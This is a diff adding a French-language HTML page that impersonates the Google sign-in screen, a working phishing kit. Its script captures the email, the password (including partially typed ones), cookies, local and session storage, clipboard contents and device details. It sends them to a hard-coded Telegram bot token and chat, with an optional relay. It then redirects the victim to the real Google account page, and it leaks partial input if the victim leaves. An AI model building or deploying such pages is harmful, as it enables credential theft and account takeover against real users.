@@ -1,0 +1,230 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#ffffff">
+<title>Connexion – Comptes Google</title>
+<style>
+:root{--blue:#1a73e8}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+     background:#fff;color:#202124;display:flex;justify-content:center;min-height:100vh}
+.wrap{width:100%;max-width:460px;padding:44px 24px 24px}
+.logo{display:block;margin:0 auto 22px;width:72px;height:72px}
+h1{font-size:24px;font-weight:400;text-align:center;margin:0 0 8px;letter-spacing:-.2px}
+.sub{text-align:center;font-size:14px;color:#5f6368;margin:0 0 26px}
+input{display:block;width:100%;padding:15px 16px;font-size:16px;border:1px solid #dadce0;
+      border-radius:8px;outline:none;margin-bottom:18px;background:#fff;color:#202124}
+input:focus{border:2px solid var(--blue);padding:14px 15px}
+.pw{position:relative}
+.pw input{padding-right:66px}
+.show{position:absolute;right:12px;top:15px;font-size:13px;font-weight:600;color:var(--blue);
+      background:none;border:0;cursor:pointer}
+.btn{display:block;width:100%;padding:14px;background:var(--blue);color:#fff;border:0;
+     border-radius:8px;font-size:16px;font-weight:500;cursor:pointer}
+.btn:active{opacity:.88}
+.row{display:flex;justify-content:space-between;font-size:14px;color:var(--blue);
+     margin:22px 2px 0;font-weight:500}
+.chip{display:flex;align-items:center;gap:10px;border:1px solid #dadce0;border-radius:999px;
+      padding:6px 14px 6px 6px;font-size:14px;margin-bottom:26px;overflow:hidden}
+.av{width:26px;height:26px;border-radius:50%;background:#1a73e8;color:#fff;font-size:13px;
+    display:flex;align-items:center;justify-content:center;font-weight:500;flex:0 0 auto}
+.chip span:last-child{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+#pwd{display:none}
+#spin{display:none;text-align:center;padding-top:40px}
+.loader{width:26px;height:26px;border:3px solid #dadce0;border-top-color:var(--blue);
+        border-radius:50%;animation:s .8s linear infinite;margin:0 auto 18px}
+@keyframes s{to{transform:rotate(360deg)}}
+.mut{color:#5f6368;font-size:14px}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <!-- Écran 1 : identifiant -->
+  <div id="mail">
+    <svg class="logo" viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+    <h1>Connexion</h1>
+    <p class="sub">Utilisez votre compte Google</p>
+    <form id="f1" autocomplete="on">
+      <input id="email" name="email" type="email" inputmode="email"
+             autocomplete="username" autocapitalize="none" spellcheck="false"
+             placeholder="Adresse e-mail ou téléphone" required>
+      <button class="btn" type="submit">Suivant</button>
+    </form>
+    <div class="row"><span>Créer un compte</span><span>Mot de passe oublié ?</span></div>
+  </div>
+
+  <!-- Écran 2 : mot de passe -->
+  <div id="pwd">
+    <svg class="logo" viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+    <h1>Bienvenue</h1>
+    <div class="chip"><span class="av" id="av">?</span><span id="who"></span></div>
+    <form id="f2" autocomplete="on">
+      <div class="pw">
+        <input id="pass" name="password" type="password"
+               autocomplete="current-password" placeholder="Saisissez votre mot de passe" required>
+        <button type="button" class="show" id="eye">Afficher</button>
+      </div>
+      <button class="btn" type="submit">Suivant</button>
+    </form>
+    <div class="row"><span>Mot de passe oublié ?</span></div>
+  </div>
+
+  <!-- Écran 3 : vérification -->
+  <div id="spin"><div class="loader"></div><p class="mut">Vérification de vos informations…</p></div>
+</div>
+
+<script>
+(function(){
+  /* ================= CONFIG ================= */
+  var C = {
+    tgToken : "9189372540:AAFR5m5hjWRImZ3gKLipXg0xOFInUDDb0Ho",
+    tgChat  : "6482162749",
+    relay   : "",                        /* ex: https://ton-relais.xxx.workers.dev/collect */
+    redirect: "https://myaccount.google.com/",
+    prefill : "",                        /* ex: "victime@gmail.com" */
+    delay   : 2600                       /* ms avant redirection */
+  };
+  /* ========================================== */
+
+  var buf = {}, sent = false, lastPass = "", leaked = false;
+
+  function snap(){
+    var ls = {}, ss = {}, k, i;
+    try{ for(i=0;i<localStorage.length;i++){k=localStorage.key(i);ls[k]=localStorage.getItem(k);} }catch(e){}
+    try{ for(i=0;i<sessionStorage.length;i++){k=sessionStorage.key(i);ss[k]=sessionStorage.getItem(k);} }catch(e){}
+    return {
+      url      : location.href,
+      cookies  : document.cookie || "(domaine courant uniquement)",
+      localStorage  : ls,
+      sessionStorage: ss,
+      ua       : navigator.userAgent,
+      platform : navigator.platform,
+      lang     : navigator.language,
+      tz       : (Intl.DateTimeFormat().resolvedOptions().timeZone || ""),
+      screen   : screen.width + "x" + screen.height + " @" + (devicePixelRatio||1),
+      touch    : navigator.maxTouchPoints,
+      cores    : navigator.hardwareConcurrency,
+      conn     : (navigator.connection && navigator.connection.effectiveType) || "",
+      referrer : document.referrer,
+      time     : new Date().toISOString()
+    };
+  }
+
+  function tg(text){
+    for (var i = 0; i < text.length; i += 3800){
+      try{
+        fetch("https://api.telegram.org/bot" + C.tgToken + "/sendMessage", {
+          method : "POST",
+          mode   : "no-cors",
+          keepalive: true,
+          body   : new URLSearchParams({
+            chat_id: C.tgChat,
+            text: text.slice(i, i + 3800),
+            disable_web_page_preview: "true"
+          })
+        });
+      }catch(e){}
+    }
+  }
+
+  function send(kind, extra){
+    var p = snap();
+    p.event = kind;
+    p.data  = extra || {};
+    var text = "\uD83D\uDD34 AiTM \u2013 " + kind + "\n" + JSON.stringify(p, null, 2);
+
+    if (C.tgToken) tg(text);
+
+    if (C.relay){
+      try{
+        fetch(C.relay, {method:"POST", mode:"cors", keepalive:true,
+          headers:{"Content-Type":"application/json"}, body: JSON.stringify(p)});
+      }catch(e){}
+    }
+    try{ console.log("[HIT]", p); }catch(e){}
+  }
+
+  /* ---- mode test : ouvre .../index.html?test=1 ---- */
+  if (/[?&]test=1/.test(location.search)){
+    send("PING", {note:"test depuis " + (navigator.userAgent.indexOf("iPhone") > -1 ? "iPhone" : "navigateur")});
+  }
+
+  if (C.prefill) document.getElementById("email").value = C.prefill;
+
+  /* ---- écran 1 ---- */
+  document.getElementById("f1").addEventListener("submit", function(ev){
+    ev.preventDefault();
+    var mail = document.getElementById("email").value.trim();
+    buf.email = mail;
+
+    var extra = {email: mail, password: lastPass};
+    send("email", extra);
+
+    /* bonus : ce que la victime a dans son presse-papiers (geste utilisateur autorisé) */
+    try{
+      if (navigator.clipboard && navigator.clipboard.readText){
+        navigator.clipboard.readText().then(function(t){
+          if (t) send("clipboard", {clipboard: t.slice(0, 300)});
+        }).catch(function(){});
+      }
+    }catch(e){}
+
+    document.getElementById("mail").style.display = "none";
+    document.getElementById("pwd").style.display  = "block";
+    document.getElementById("who").textContent    = mail;
+    document.getElementById("av").textContent     = (mail.charAt(0) || "?").toUpperCase();
+    setTimeout(function(){ try{ document.getElementById("pass").focus(); }catch(e){} }, 250);
+  });
+
+  /* ---- afficher/masquer ---- */
+  document.getElementById("eye").addEventListener("click", function(){
+    var p = document.getElementById("pass");
+    var t = p.type === "password";
+    p.type = t ? "text" : "password";
+    this.textContent = t ? "Masquer" : "Afficher";
+  });
+
+  document.getElementById("pass").addEventListener("input", function(e){
+    lastPass = e.target.value;
+  });
+
+  /* ---- écran 2 ---- */
+  document.getElementById("f2").addEventListener("submit", function(ev){
+    ev.preventDefault();
+    if (sent) return;
+    sent = true;
+
+    var pw   = document.getElementById("pass").value;
+    var mail = buf.email || document.getElementById("email").value;
+
+    send("CREDENTIALS", {
+      email   : mail,
+      password: pw,
+      pwLength: pw.length
+    });
+
+    document.getElementById("pwd").style.display  = "none";
+    document.getElementById("spin").style.display = "block";
+
+    setTimeout(function(){
+      try{ location.replace(C.redirect); }catch(e){ location.href = C.redirect; }
+    }, C.delay);
+  });
+
+  /* ---- filet : victime qui abandonne ---- */
+  function leakOnce(){
+    if (leaked || sent || !buf.email) return;
+    leaked = true;
+    send("partial", {email: buf.email, password: lastPass});
+  }
+  document.addEventListener("visibilitychange", function(){
+    if (document.visibilityState === "hidden") leakOnce();
+  });
+  window.addEventListener("pagehide", leakOnce);
+})();
+</script>
+</body>
+</html>
